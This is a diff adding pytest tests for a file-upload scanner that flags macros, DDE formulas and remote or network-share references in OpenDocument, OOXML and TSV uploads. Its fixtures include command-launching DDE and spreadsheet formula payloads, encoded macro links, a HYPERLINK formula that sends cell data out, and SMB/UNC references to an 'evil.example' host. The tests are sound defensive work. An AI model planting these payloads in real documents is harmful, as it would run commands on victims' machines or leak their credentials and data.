@@ -486,7 +486,7 @@ def test_parts_are_skipped_only_when_parsing_them_would_find_nothing(
         for _ in range(1500)
     ]
     searched = [refusal(document) for document in documents]
-    monkeypatch.setattr(office, "_may_matter", lambda pieces, encoding: True)
+    monkeypatch.setattr(office, "_may_matter", lambda pieces, encoding, *, odf: True)
     parsed = [refusal(document) for document in documents]
     assert searched == parsed
     assert sum(verdict is not None for verdict in parsed) > 500  # enough of them matter
@@ -703,3 +703,157 @@ def test_csv_formula_scanning_is_linear(csv: bytes) -> None:
     started = time.perf_counter()
     codes(csv, "a.csv", presets.DOCUMENTS)
     assert time.perf_counter() - started < 2
+
+
+# --------------------------------------------------------------------------- #
+# OpenDocument, network shares and TSV (security review, 2026-12)
+# --------------------------------------------------------------------------- #
+
+
+def odt_with(content: str, *, part: str = "content.xml") -> bytes:
+    names = ("office", "text", "draw", "script", "xlink", "table", "presentation", "form", "meta")
+    spaces = " ".join(f'xmlns:{n}="urn:{n}"' for n in names)
+    root = f"<office:document-content {spaces}>{content}</office:document-content>"
+    return corpus.odt(extra={part: root.encode()})
+
+
+SCRIPT = "vnd.sun.star.script:Standard.M.Main?language=Basic&amp;location=document"
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        f'<script:event-listener script:event-name="dom:load" xlink:href="{SCRIPT}"/>',
+        '<script:event-listener script:language="ooo:script" script:macro-name="M"/>',
+        '<presentation:event-listener presentation:action="execute" xlink:href="calc.exe"/>',
+        f'<text:a xlink:href="{SCRIPT}">x</text:a>',
+        '<text:a xlink:href="macro:///Standard.M.Main">x</text:a>',
+        '<text:a xlink:href="&#109;acro:///Standard.M.Main">x</text:a>',
+        '<form:button xlink:href=".uno:Quit"/>',
+        '<text:dde-connection-decl office:dde-application="soffice" office:dde-topic="x"/>',
+        '<table:table-cell table:formula="of:=DDE(&quot;cmd&quot;;&quot;/c&quot;;1)"/>',
+        '<table:table-cell table:formula="of:=&#68;&#68;&#69;(1;2;3)"/>',
+        "<table:table-cell table:formula=\"msoxl:=cmd|'/c calc'!A0\"/>",
+    ],
+)
+def test_opendocument_active_content(content: str) -> None:
+    assert codes(odt_with(content), "a.odt") == ("office_macros",)
+    assert codes(odt_with(content, part="styles.xml"), "a.odt") == ("office_macros",)
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        '<draw:object xlink:href="https://evil.example/x.ods"/>',
+        '<draw:object-ole xlink:href="file://evil.example/s/x.odt"/>',
+        '<text:section-source xlink:href="https://evil.example/x.odt"/>',
+        '<table:table-source xlink:href="https://evil.example/x.ods"/>',
+        '<draw:floating-frame xlink:href="https://evil.example/"/>',
+        '<meta:template xlink:href="https://evil.example/x.ott"/>',
+        '<draw:image xlink:href="file://evil.example/s/x.png"/>',
+        '<draw:image xlink:href="\\\\evil.example\\s\\x.png"/>',
+        '<draw:image xlink:href="smb://evil.example/s/x.png"/>',
+    ],
+)
+def test_opendocument_remote_content(content: str) -> None:
+    assert codes(odt_with(content), "a.odt") == ("office_external_reference",)
+    lax = presets.DOCUMENTS.replace(content_checks=(OfficeMacros(block_external_references=False),))
+    assert codes(odt_with(content), "a.odt", lax) == ()
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        '<text:a xlink:href="https://example.com/">x</text:a>',
+        '<text:a xlink:href="file://server/share/x.odt">x</text:a>',  # asks first
+        '<draw:object xlink:href="./Object 1"/>',
+        '<draw:image xlink:href="Pictures/1.png"/>',
+        '<draw:image xlink:href="https://example.com/logo.png"/>',  # as in OOXML
+        '<meta:template xlink:href="file:///C:/Templates/letter.ott"/>',
+        '<presentation:event-listener presentation:action="next-page"/>',
+        '<table:table-cell table:formula="of:=ADDE(1)+SUM([.A1:.A3])"/>',
+        "<text:p>DDE( and macro: in the text</text:p>",
+    ],
+)
+def test_ordinary_opendocument_content(content: str) -> None:
+    assert codes(odt_with(content), "a.odt") == ()
+
+
+def test_encrypted_opendocument_cannot_be_checked() -> None:
+    entry = b"<m:file-entry><m:encryption-data/></m:file-entry>"
+    manifest = b'<m:manifest xmlns:m="urn:m">' + entry + b"</m:manifest>"
+    document = corpus.odt(extra={"META-INF/manifest.xml": manifest})
+    assert refusal(document, "a.odt") == UNCHECKABLE
+
+
+def random_odf_part(rng: random.Random) -> str:
+    def spell(text: str) -> str:
+        return "".join(f"&#{ord(c)};" if rng.random() < 0.15 else c for c in text)
+
+    target = rng.choice(["macro:///a", "smb://e/s", "x.png", "https://e/x", "file://e/s", ".uno:A"])
+    formula = rng.choice(["of:=DDE(1)", "of:=SUM(1)", "of:=dde (1)", "of:=XDDE(1)", "DDE"])
+    return "".join(
+        rng.choice(
+            [
+                f'<draw:image xlink:href="{spell(target)}"/>',
+                f'<draw:object xlink:href="{spell(target)}"/>',
+                f'<table:table-cell table:formula="{spell(formula)}"/>',
+                f"<text:p>{spell(formula)} {spell(target)}</text:p>",
+                "<text:p>nothing</text:p>",
+                "<script:event-listener/>",
+            ]
+        )
+        for _ in range(rng.randrange(1, 4))
+    )
+
+
+def test_opendocument_parts_are_skipped_only_when_harmless(monkeypatch: pytest.MonkeyPatch) -> None:
+    from uploadshield.checks import office
+
+    rng = random.Random(20261223)
+    documents = [odt_with(random_odf_part(rng)) for _ in range(800)]
+    searched = [codes(d, "a.odt") for d in documents]
+    monkeypatch.setattr(office, "_may_matter", lambda pieces, encoding, *, odf: True)
+    parsed = [codes(d, "a.odt") for d in documents]
+    assert searched == parsed
+    assert sum(map(bool, parsed)) > 200
+    assert not all(parsed)
+
+
+def relationship(kind: str, target: str) -> bytes:
+    base = "http://schemas.openxmlformats.org/officeDocument/2006/relationships/"
+    rels = (
+        '<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
+        f'<Relationship Id="r9" Type="{base}{kind}" Target="{target}" TargetMode="External"/>'
+        "</Relationships>"
+    )
+    return corpus.ooxml("docx", extra={"word/_rels/document.xml.rels": rels.encode()})
+
+
+@pytest.mark.parametrize(
+    ("kind", "target", "refused"),
+    [
+        ("image", r"\\evil.example\s\x.png", True),
+        ("image", "file://///evil.example/s/x.png", True),
+        ("image", "file://evil.example/s/x.png", True),
+        ("image", r"\\?\UNC\evil.example\s\x.png", True),
+        ("image", "%5C%5Cevil.example/s/x.png", True),
+        ("video", "smb://evil.example/s/x.mp4", True),
+        ("aFChunk", "https://evil.example/x.html", True),
+        ("image", "https://example.com/logo.png", False),
+        ("image", "file:///C:/Users/me/x.png", False),
+        ("image", r"\\?\C:\x.png", False),
+        ("hyperlink", r"\\server\share\x.docx", False),
+        ("externalLinkPath", r"file:///\\server\share\x.xlsx", False),
+    ],
+)
+def test_ooxml_network_shares(kind: str, target: str, refused: bool) -> None:
+    expected = ("office_external_reference",) if refused else ()
+    assert codes(relationship(kind, target), "a.docx") == expected
+
+
+def test_tsv_files_follow_the_rules_of_csv_files() -> None:
+    policy = Policy(allowed_types={"text/tab-separated-values"})
+    assert codes(b"a\tb\n=cmd|' /C calc'!A0\t1\n", "a.tsv", policy) == ("office_macros",)
+    assert codes(b'a\tb\n=HYPERLINK("http://e/?"&A1)\t1\n', "a.tsv", policy) == ("office_macros",)
+    assert codes(b"a\tb\n-1\t=SUM(A1:A2)\n", "a.tsv", policy) == ()
